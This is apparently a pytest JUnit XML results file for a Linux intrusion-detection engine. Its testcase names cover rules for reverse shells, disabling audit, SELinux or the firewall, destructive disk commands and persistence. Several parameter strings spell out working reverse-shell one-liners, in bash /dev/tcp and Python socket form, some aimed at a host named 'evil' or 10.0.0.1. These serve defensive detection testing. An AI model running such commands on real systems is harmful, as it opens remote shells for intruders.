classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-SSH_AUTHORIZED_KEYS_WRITE_V1-argv18-benign18-85-critical-persistence]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-ROOT_USER_ADD_V1-argv19-benign19-85-critical-privilege_configuration]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-BASH_SOCKET_SHELL_V1-argv0-benign0-90-critical-network_shell]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-NETCAT_EXEC_SHELL_V1-argv1-benign1-90-critical-network_shell]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-SOCAT_SHELL_V1-argv2-benign2-90-critical-network_shell]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-PYTHON_SOCKET_SHELL_V1-argv3-benign3-95-critical-network_shell]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-PERL_SOCKET_SHELL_V1-argv4-benign4-90-critical-network_shell]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-PHP_SOCKET_SHELL_V1-argv5-benign5-90-critical-network_shell]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-RUBY_SOCKET_SHELL_V1-argv6-benign6-90-critical-network_shell]" time="0.002" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-DOWNLOAD_PIPE_SHELL_V1-argv7-benign7-75-high-staged_execution]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-DECODE_PIPE_SHELL_V1-argv8-benign8-70-high-encoded_execution]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-SHELL_HISTORY_DISABLE_V1-argv9-benign9-35-medium-defense_evasion]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-AUDIT_DISABLE_V1-argv10-benign10-85-critical-defense_evasion]" time="0.002" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-SETUID_SHELL_V1-argv11-benign11-80-critical-privilege_configuration]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-RAW_DEVICE_OVERWRITE_V1-argv12-benign12-100-critical-destructive_command]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-RECURSIVE_ROOT_DELETE_V1-argv13-benign13-100-critical-destructive_command]" time="0.081" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-STRATUM_MINER_V1-argv14-benign14-60-high-resource_abuse]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-SELINUX_ENFORCE_DISABLE_V1-argv15-benign15-85-critical-defense_evasion]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-FIREWALL_DISABLE_V1-argv16-benign16-60-high-defense_evasion]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-FILE_IMMUTABLE_SET_V1-argv17-benign17-50-medium-persistence]" time="0.006" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-SSH_AUTHORIZED_KEYS_WRITE_V1-argv18-benign18-85-critical-persistence]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-ROOT_USER_ADD_V1-argv19-benign19-85-critical-privilege_configuration]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[pid-True]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[pid-731]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[pid-0]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[pid-2147483648]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[ppid--1]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[uid-True]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[started_at-not-a-time]" time="0.007" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[started_at-2026-11-14T03:00:00]" time="0.008" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[started_at-123]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[command_line_complete-true]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[command_line_complete-1]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[command_line-auditctl -e 0]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[command_line-value12]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[command_line-value13]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[command_line-value14]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[command_line-value15]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[command_line-value16]" time="0.007" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[executable-None]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[executable-auditctl]" time="0.002" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[executable-/usr/../bin/auditctl]" time="0.002" /><testcase classname="tests.detection.test_command_line" name="test_malformed_direct_event_fails_closed[name-]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv0]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv1]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv2]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv3]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv4]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv5]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv6]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv7]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv8]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv9]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv10]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv11]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv12]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv13]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv14]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv15]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv16]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv17]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv18]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv19]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv20]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv21]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv22]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv23]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv24]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv25]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv26]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv27]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_benign_help_comments_strings_and_missing_operations_are_quiet[argv28]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_supported_equivalent_command_forms[BASH_SOCKET_SHELL_V1-argv0]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_supported_equivalent_command_forms[NETCAT_EXEC_SHELL_V1-argv1]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_supported_equivalent_command_forms[PYTHON_SOCKET_SHELL_V1-argv2]" time="0.009" /><testcase classname="tests.detection.test_command_line" name="test_supported_equivalent_command_forms[DECODE_PIPE_SHELL_V1-argv3]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_supported_equivalent_command_forms[SHELL_HISTORY_DISABLE_V1-argv4]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_supported_equivalent_command_forms[SHELL_HISTORY_DISABLE_V1-argv5]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_supported_equivalent_command_forms[AUDIT_DISABLE_V1-argv6]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_supported_equivalent_command_forms[SETUID_SHELL_V1-argv7]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_supported_equivalent_command_forms[RAW_DEVICE_OVERWRITE_V1-argv8]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_supported_equivalent_command_forms[RECURSIVE_ROOT_DELETE_V1-argv9]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_language_rule_does_not_invent_other_language_evidence[PERL_SOCKET_SHELL_V1-argv0]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_language_rule_does_not_invent_other_language_evidence[PHP_SOCKET_SHELL_V1-argv1]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_language_rule_does_not_invent_other_language_evidence[RUBY_SOCKET_SHELL_V1-argv2]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_safe_loopback_fixture_syntax_is_recognized_from_observed_commands" time="0.009" /><testcase classname="tests.detection.test_command_line" name="test_shell_symlink_dispatch_uses_actual_shell_executable_family" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_python_requires_actual_shell_dispatch_and_valid_socket_fd_wiring[import socket,os,subprocess;s=socket.socket();s.connect((&quot;127.0.0.1&quot;,4444));os.dup2(s,0);os.dup2(s,1);os.dup2(s,2);subprocess.call([&quot;/bin/sh&quot;,&quot;-i&quot;])]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_python_requires_actual_shell_dispatch_and_valid_socket_fd_wiring[import socket,os,subprocess;s=socket.socket();s.connect((&quot;127.0.0.1&quot;,4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([&quot;/bin/sh&quot;,&quot;-i&quot;],executable=&quot;/bin/echo&quot;)]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_python_requires_actual_shell_dispatch_and_valid_socket_fd_wiring[import socket,os,subprocess;s=socket.socket();s.connect((&quot;127.0.0.1&quot;,4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([&quot;/bin/sh&quot;,&quot;-i&quot;],stdin=subprocess.PIPE,stdout=subprocess.PIPE)]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_python_requires_actual_shell_dispatch_and_valid_socket_fd_wiring[import socket,os,subprocess;s=socket.socket();s.connect((&quot;127.0.0.1&quot;,4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([&quot;/bin/sh&quot;,&quot;-c&quot;,&quot;echo safe&quot;])]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_bounds_and_literal_provenance_are_required_even_for_positive_predicates[argv0]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_bounds_and_literal_provenance_are_required_even_for_positive_predicates[argv1]" time="0.002" /><testcase classname="tests.detection.test_command_line" name="test_bounds_and_literal_provenance_are_required_even_for_positive_predicates[argv2]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i 2&gt; /dev/tcp/127.0.0.1/4444 0&lt;&amp;1]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i &gt; /dev/tcp/127.0.0.1/4444 0&lt;&amp;1 &gt; /dev/null]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i &gt; /dev/tcp/127.0.0.1/4444 0&lt;&amp;1 1&gt;/dev/null]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i &gt; /dev/tcp/127.0.0.1/4444 0&lt;&amp;1 0&lt;/dev/null]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i 0&lt;&amp;1 &gt; /dev/tcp/127.0.0.1/4444]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i 2 &gt; /dev/tcp/127.0.0.1/4444 0&lt;&amp;1]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i '1'&gt; /dev/tcp/127.0.0.1/4444 0&lt;&amp;1]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_socket_shell_requires_final_stdin_stdout_mapping_in_redirect_order[bash -i \\1&gt; /dev/tcp/127.0.0.1/4444 0&lt;&amp;1]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[bs=0]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[bs=-1]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[bs=garbage]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[ibs=0]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[obs=0]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[cbs=-5]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[count=-1]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[seek=-1]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[skip=-1]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[nonsense=1]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[status=invalid]" time="0.003" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[iflag=invalid]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_rejects_obviously_invalid_dd_operands[conv=invalid]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_socket_shell_accepts_explicit_and_restored_bidirectional_socket_mapping[bash -i 1&gt; /dev/tcp/127.0.0.1/4444 0&lt;&amp;1 2&gt;&amp;1]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_socket_shell_accepts_explicit_and_restored_bidirectional_socket_mapping[bash -i 0&lt;&gt; /dev/tcp/127.0.0.1/4444 1&gt;&amp;0 2&gt;&amp;1]" time="0.005" /><testcase classname="tests.detection.test_command_line" name="test_socket_shell_accepts_explicit_and_restored_bidirectional_socket_mapping[bash -i &gt; /dev/tcp/127.0.0.1/4444 0&lt;&amp;1 1&gt;/dev/null 1&gt;&amp;0]" time="0.004" /><testcase classname="tests.detection.test_command_line" name="test_raw_overwrite_still_accepts_supported_valid_dd_operands" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_selinux_disable[argv0-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_selinux_disable[argv1-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_selinux_disable[argv2-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_selinux_disable[argv3-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_selinux_disable[argv4-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_selinux_disable[argv5-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_selinux_disable[argv6-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_firewall_disable[argv0-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_firewall_disable[argv1-False]" time="0.003" /><testcase classname="tests.detection.test_command_line_families" name="test_firewall_disable[argv2-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_firewall_disable[argv3-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_firewall_disable[argv4-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_firewall_disable[argv5-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_firewall_disable[argv6-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_firewall_disable[argv7-False]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_firewall_disable[argv8-False]" time="0.006" /><testcase classname="tests.detection.test_command_line_families" name="test_immutable_set[argv0-True]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_immutable_set[argv1-True]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_immutable_set[argv2-True]" time="0.008" /><testcase classname="tests.detection.test_command_line_families" name="test_immutable_set[argv3-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_immutable_set[argv4-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_immutable_set[argv5-False]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_immutable_set[argv6-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_authorized_key_write[argv0-True]" time="0.006" /><testcase classname="tests.detection.test_command_line_families" name="test_authorized_key_write[argv1-True]" time="0.006" /><testcase classname="tests.detection.test_command_line_families" name="test_authorized_key_write[argv2-True]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_authorized_key_write[argv3-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_authorized_key_write[argv4-False]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_authorized_key_write[argv5-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_authorized_key_write[argv6-False]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_socat_shell[argv0-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_socat_shell[argv1-True]" time="0.007" /><testcase classname="tests.detection.test_command_line_families" name="test_socat_shell[argv2-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_socat_shell[argv3-True]" time="0.007" /><testcase classname="tests.detection.test_command_line_families" name="test_socat_shell[argv4-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_socat_shell[argv5-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_socat_shell[argv6-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_socat_shell[argv7-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_root_user_add[argv0-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_root_user_add[argv1-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_root_user_add[argv2-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_root_user_add[argv3-False]" time="0.007" /><testcase classname="tests.detection.test_command_line_families" name="test_root_user_add[argv4-False]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_root_user_add[argv5-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_root_user_add[argv6-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_fd_socket_reverse_shell[exec 5&lt;&gt;/dev/tcp/10.0.0.1/4444; bash -i &gt;&amp;5 &lt;&amp;5-True]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_fd_socket_reverse_shell[exec 3&lt;&gt;/dev/tcp/evil/443; sh -i 0&lt;&amp;3 1&gt;&amp;3 2&gt;&amp;3-True]" time="0.007" /><testcase classname="tests.detection.test_command_line_families" name="test_fd_socket_reverse_shell[exec 9&lt;&gt;/dev/tcp/host/9001; /bin/bash -i &gt;&amp;9 0&lt;&amp;9-True]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_fd_socket_reverse_shell[exec 5&lt;&gt;/dev/tcp/host/80; curl -s &lt;&amp;5-False]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_fd_socket_reverse_shell[exec 5&lt; /tmp/f; bash -i &gt;&amp;5 &lt;&amp;5-False]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_fd_socket_reverse_shell[exec 5&lt;&gt;/dev/tcp/h/1; bash -i &gt;&amp;5-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv0-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv1-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv2-True]" time="0.005" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv3-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv4-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv5-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv6-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv7-True]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv8-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv9-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv10-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv11-False]" time="0.004" /><testcase classname="tests.detection.test_command_line_families" name="test_security_tool_tamper[argv12-False]" time="0.004" /><testcase classname="tests.detection.test_credentials" name="test_effective_uid_zero_transition_matches_exact_source_event" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_legitimate_transition_remains_low" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_nonmatches_do_not_invent_privilege_escalation[namespace]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_nonmatches_do_not_invent_privilege_escalation[namespace_inode]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_nonmatches_do_not_invent_privilege_escalation[drop]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_nonmatches_do_not_invent_privilege_escalation[ruid_only]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_nonmatches_do_not_invent_privilege_escalation[wrong_source]" time="0.003" /><testcase classname="tests.detection.test_credentials" name="test_nonmatches_do_not_invent_privilege_escalation[wrong_type]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_malformed_direct_model_fails_closed[tid-True]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_malformed_direct_model_fails_closed[tid-0]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_malformed_direct_model_fails_closed[kernel_entry_time_ns--1]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_malformed_direct_model_fails_closed[process_start_time_ns-9223372036854775808]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_malformed_direct_model_fails_closed[subject_scope-process]" time="0.003" /><testcase classname="tests.detection.test_credentials" name="test_malformed_direct_model_fails_closed[capture_method-polling]" time="0.003" /><testcase classname="tests.detection.test_credentials" name="test_malformed_direct_model_fails_closed[before-value6]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_malformed_direct_model_fails_closed[after-None]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_malformed_direct_model_fails_closed[boot_id-invalid]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_malformed_direct_model_fails_closed[observed_fields_version-True]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_wire_contract_preserves_exact_credential_data_and_rejects_unknown_fields" time="0.008" /><testcase classname="tests.detection.test_credentials" name="test_credential_coverage_gap_never_claims_polling_recovery[realtime_credentials-unavailable-True]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_credential_coverage_gap_never_claims_polling_recovery[realtime_credentials-realtime-True]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_credential_coverage_gap_never_claims_polling_recovery[realtime_credentials-polling-False]" time="0.002" /><testcase classname="tests.detection.test_credentials" name="test_credential_coverage_gap_never_claims_polling_recovery[realtime_process-realtime-False]" time="0.002" /><testcase classname="tests.detection.test_engine" name="test_registry_indexes_rules_and_rejects_duplicate_ids" time="0.003" /><testcase classname="tests.detection.test_engine" name="test_engine_returns_results_only_for_matching_relevant_rules" time="0.001" /><testcase classname="tests.detection.test_engine" name="test_engine_returns_no_results_for_event_without_registered_rules" time="0.001" /><testcase classname="tests.detection.test_engine" name="test_default_engine_keeps_raw_process_and_coverage_evidence_without_noise[process.started]" time="0.002" /><testcase classname="tests.detection.test_engine" name="test_default_engine_keeps_raw_process_and_coverage_evidence_without_noise[process.exec_observed]" time="0.001" /><testcase classname="tests.detection.test_engine" name="test_default_engine_keeps_raw_process_and_coverage_evidence_without_noise[process.exited]" time="0.001" /><testcase classname="tests.detection.test_engine" name="test_default_engine_keeps_raw_process_and_coverage_evidence_without_noise[telemetry.coverage_gap]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_zero_link_final_file_has_low_score_and_exact_event_reference" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_match_uses_file_evidence_instead_of_a_path_pattern[/usr/bin/true]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_match_uses_file_evidence_instead_of_a_path_pattern[./owned-copy]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_match_uses_file_evidence_instead_of_a_path_pattern[/proc/self/fd/3]" time="0.003" /><testcase classname="tests.detection.test_exec_file" name="test_linked_legitimate_executable_is_not_zero_link_activity[1]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_linked_legitimate_executable_is_not_zero_link_activity[2]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_linked_legitimate_executable_is_not_zero_link_activity[4294967295]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_legitimate_anonymous_execution_is_not_a_high_risk_malware_verdict" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_missing_capture_is_not_manufactured_into_zero_links[unknown]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_missing_capture_is_not_manufactured_into_zero_links[unavailable]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[link_count-False]" time="0.003" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[link_count-0]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[link_count-0.0]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[link_count--1]" time="0.002" /><testcase classname="tests.detection.test_exec_file" 